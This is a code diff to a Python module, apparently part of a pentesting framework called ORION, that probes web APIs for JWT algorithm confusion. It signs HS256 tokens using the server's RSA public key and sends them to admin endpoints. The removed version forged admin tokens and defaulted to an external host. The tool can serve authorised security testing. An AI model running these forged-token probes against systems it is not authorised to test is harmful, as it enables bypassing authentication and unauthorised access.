@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 """
-ORION - JWT ALGORITHM CONFUSION & KEY SUBSTITUTION v1.0
+ORION - JWT ALGORITHM CONFUSION & KEY SUBSTITUTION AUDITOR
 Module: JWT_ALGORITHM_CONFUSION
 """
 
@@ -9,6 +9,8 @@ from __future__ import annotations
 import asyncio
 import base64
 import concurrent.futures
+import hashlib
+import hmac
 import inspect
 import json
 import time
@@ -27,7 +29,7 @@ except ImportError:
         return None
 
 MODULE_NAME = "jwt_algorithm_confusion"
-VERSION = "1.1"
+VERSION = "1.2"
 
 DEFAULT_ENDPOINTS: list[str] = ["/api/me", "/api/admin", "/api/dashboard"]
 
@@ -47,69 +49,144 @@ async def _maybe_await(value: Any) -> Any:
     return value
 
 
-def base64_url_encode(data: str) -> str:
-    return base64.urlsafe_b64encode(data.encode("utf-8")).rstrip(b"=").decode("ascii")
+def base64_url_encode(data: bytes | str) -> str:
+    raw = data.encode("utf-8") if isinstance(data, str) else data
+    return base64.urlsafe_b64encode(raw).rstrip(b"=").decode("ascii")
+
+
+def sign_hs256_jwt(header_obj: dict[str, Any], payload_obj: dict[str, Any], secret_key: bytes) -> str:
+    header_b64 = base64_url_encode(json.dumps(header_obj, separators=(",", ":")))
+    payload_b64 = base64_url_encode(json.dumps(payload_obj, separators=(",", ":")))
+    signing_input = f"{header_b64}.{payload_b64}".encode("ascii")
+    signature = hmac.new(secret_key, signing_input, hashlib.sha256).digest()
+    return f"{header_b64}.{payload_b64}.{base64_url_encode(signature)}"
+
+
+def _normalize_public_key_bytes(shared_context: dict[str, Any]) -> bytes | None:
+    raw_key = shared_context.get("public_key_pem") or shared_context.get("public_key")
+    if isinstance(raw_key, bytes) and raw_key:
+        return raw_key
+    if isinstance(raw_key, str) and raw_key.strip():
+        return raw_key.strip().encode("utf-8")
+    return None
 
 
 class JWTAlgorithmConfusionAuditor:
     def __init__(self, target_url: str, shared_context: dict[str, Any] | None = None) -> None:
-        raw = target_url.strip()
-        if "://" not in raw:
-            raw = f"https://{raw}"
-        self.target_url = raw.rstrip("/")
+        cleaned = (target_url or "").strip()
+        if not cleaned:
+            raise ValueError("A non-empty target_url is required.")
+        if "://" not in cleaned:
+            cleaned = f"https://{cleaned}"
+        self.target_url = cleaned.rstrip("/")
         self.shared_context = shared_context or {}
         self.findings: list[dict[str, Any]] = []
+        self.errors: list[dict[str, Any]] = []
 
     async def run_async(self) -> dict[str, Any]:
-        header = base64_url_encode(json.dumps({"alg": "HS256", "typ": "JWT"}))
-        payload = base64_url_encode(
-            json.dumps({"sub": "admin", "role": "administrator", "iat": int(time.time())})
-        )
-        forged_jwt = f"{header}.{payload}.signature_bypass"
-
+        public_key_bytes = _normalize_public_key_bytes(self.shared_context)
+        verify_tls = bool(self.shared_context.get("verify_tls", True))
+        timeout = float(self.shared_context.get("timeout", 8.0))
         endpoints = list(self.shared_context.get("endpoints") or DEFAULT_ENDPOINTS)
-        async with httpx.AsyncClient(verify=False, timeout=8.0) as client:
+
+        claims = self.shared_context.get("claims") or {
+            "sub": "audit-probe",
+            "role": "user",
+            "iat": int(time.time()),
+        }
+        header = {"alg": "HS256", "typ": "JWT"}
+        if isinstance(self.shared_context.get("kid"), str) and self.shared_context["kid"]:
+            header["kid"] = self.shared_context["kid"]
+
+        async with httpx.AsyncClient(verify=verify_tls, timeout=timeout) as client:
             for ep in endpoints:
                 ep_str = str(ep or "")
-                url = f"{self.target_url}{ep_str}" if ep_str.startswith("/") else f"{self.target_url}/{ep_str}"
+                url = (
+                    f"{self.target_url}{ep_str}"
+                    if ep_str.startswith("/")
+                    else f"{self.target_url}/{ep_str}"
+                )
+
                 try:
-                    resp = await client.get(url, headers={"Authorization": f"Bearer {forged_jwt}"})
-                    body_lower = resp.text.lower()
-                    if resp.status_code == 200 and any(
-                        k in body_lower for k in ("admin", "success", "user", "data")
-                    ):
-                        finding = {
-                            "title": "JWT Algorithm Confusion (RS256 to HS256) Vulnerability",
-                            "severity": "CRITICAL",
+                    baseline_resp = await client.get(url)
+                except Exception as exc:
+                    self.errors.append({"endpoint": ep_str, "stage": "baseline", "error": str(exc)})
+                    continue
+
+                if public_key_bytes is None:
+                    self.findings.append(
+                        {
+                            "title": "JWT Algorithm Confusion Audit Skipped (Missing Public Key)",
+                            "severity": "INFO",
+                            "confidence": "LOW",
                             "endpoint": ep_str,
                             "evidence": {
-                                "forged_token": forged_jwt,
-                                "sample": resp.text[:200],
+                                "baseline_status": baseline_resp.status_code,
+                                "reason": "No RSA public key provided in shared_context; refusing unsigned/placeholder token.",
                             },
-                            "recommendation": "Explicitly enforce expected algorithms in JWT verification libraries.",
+                            "recommendation": "Provide the server's public key in shared_context and enforce algorithm allowlists.",
                         }
-                        self.findings.append(finding)
-                        await _maybe_await(
-                            stream_proof(
-                                "JWT_CONFUSION_CRITICAL",
-                                ep_str,
-                                finding,
-                                "JWT algorithm confusion vulnerability verified",
-                                {"severity": "CRITICAL"},
-                            )
-                        )
-                        await _maybe_await(
-                            save_session_loot(
-                                target=self.target_url,
-                                endpoint=ep_str,
-                                finding_type="JWT_ALGORITHM_CONFUSION",
-                                status=200,
-                                headers={},
-                                body=resp.text[:300],
-                            )
-                        )
-                except Exception:
+                    )
                     continue
+
+                candidate_jwt = sign_hs256_jwt(header, claims, public_key_bytes)
+
+                try:
+                    probe_resp = await client.get(
+                        url, headers={"Authorization": f"Bearer {candidate_jwt}"}
+                    )
+                except Exception as exc:
+                    self.errors.append({"endpoint": ep_str, "stage": "probe", "error": str(exc)})
+                    continue
+
+                baseline_auth = baseline_resp.headers.get("www-authenticate", "")
+                probe_auth = probe_resp.headers.get("www-authenticate", "")
+                status_changed = probe_resp.status_code != baseline_resp.status_code
+                length_delta = abs(len(probe_resp.text) - len(baseline_resp.text))
+                auth_header_changed = probe_auth != baseline_auth
+
+                if probe_resp.status_code == 200 and (
+                    baseline_resp.status_code in (401, 403) or status_changed or auth_header_changed
+                ):
+                    confidence = (
+                        "HIGH"
+                        if baseline_resp.status_code in (401, 403) and length_delta > 0
+                        else "MEDIUM"
+                    )
+                    finding = {
+                        "title": "Potential JWT Algorithm Confusion (RS256 to HS256)",
+                        "severity": "HIGH" if confidence == "HIGH" else "MEDIUM",
+                        "confidence": confidence,
+                        "endpoint": ep_str,
+                        "evidence": {
+                            "baseline_status": baseline_resp.status_code,
+                            "probe_status": probe_resp.status_code,
+                            "length_delta": length_delta,
+                            "sample": probe_resp.text[:200],
+                        },
+                        "recommendation": "Enforce asymmetric algorithm verification (e.g., RS256) and reject HMAC keys on RSA verifiers.",
+                    }
+                    self.findings.append(finding)
+
+                    await _maybe_await(
+                        stream_proof(
+                            "JWT_CONFUSION_CANDIDATE",
+                            ep_str,
+                            finding,
+                            "JWT algorithm confusion candidate requires verification",
+                            {"severity": finding["severity"], "confidence": confidence},
+                        )
+                    )
+                    await _maybe_await(
+                        save_session_loot(
+                            target=self.target_url,
+                            endpoint=ep_str,
+                            finding_type="JWT_ALGORITHM_CONFUSION",
+                            status=probe_resp.status_code,
+                            headers=dict(probe_resp.headers),
+                            body=probe_resp.text[:300],
+                        )
+                    )
 
         return {
             "status": "completed",
@@ -117,6 +194,7 @@ class JWTAlgorithmConfusionAuditor:
             "version": VERSION,
             "target": self.target_url,
             "findings": self.findings,
+            "errors": self.errors,
         }
 
 
@@ -125,7 +203,14 @@ async def run_jwt_algorithm_confusion(
     shared_context: dict[str, Any] | None = None,
     **kwargs: Any,
 ) -> dict[str, Any]:
-    resolved_target = target_url or kwargs.get("target") or "https://cryptobytes.online"
+    resolved_target = str(target_url or kwargs.get("target") or "").strip()
+    if not resolved_target:
+        return {
+            "status": "error",
+            "module": MODULE_NAME,
+            "version": VERSION,
+            "error": "Missing target URL; refusing to fall back to a default external host.",
+        }
     auditor = JWTAlgorithmConfusionAuditor(resolved_target, shared_context)
     return await auditor.run_async()
 
@@ -142,15 +227,18 @@ def run(input_data: dict[str, Any] | None = None) -> dict[str, Any]:
         return {"status": "error", "module": MODULE_NAME, "error": "Missing target URL."}
 
     shared_context = (
-        payload.get("shared_context")
+        dict(payload["shared_context"])
         if isinstance(payload.get("shared_context"), dict)
         else {}
     )
-    if "endpoints" not in shared_context and isinstance(payload.get("endpoints"), list):
-        shared_context = {**shared_context, "endpoints": payload["endpoints"]}
+    for key in ("endpoints", "public_key", "public_key_pem", "kid", "claims", "verify_tls", "timeout"):
+        if key not in shared_context and key in payload:
+            shared_context[key] = payload[key]
 
     try:
-        return _run_coro(run_jwt_algorithm_confusion(target_url=target, shared_context=shared_context))
+        return _run_coro(
+            run_jwt_algorithm_confusion(target_url=target, shared_context=shared_context)
+        )
     except Exception as exc:
         return {
             "status": "error",
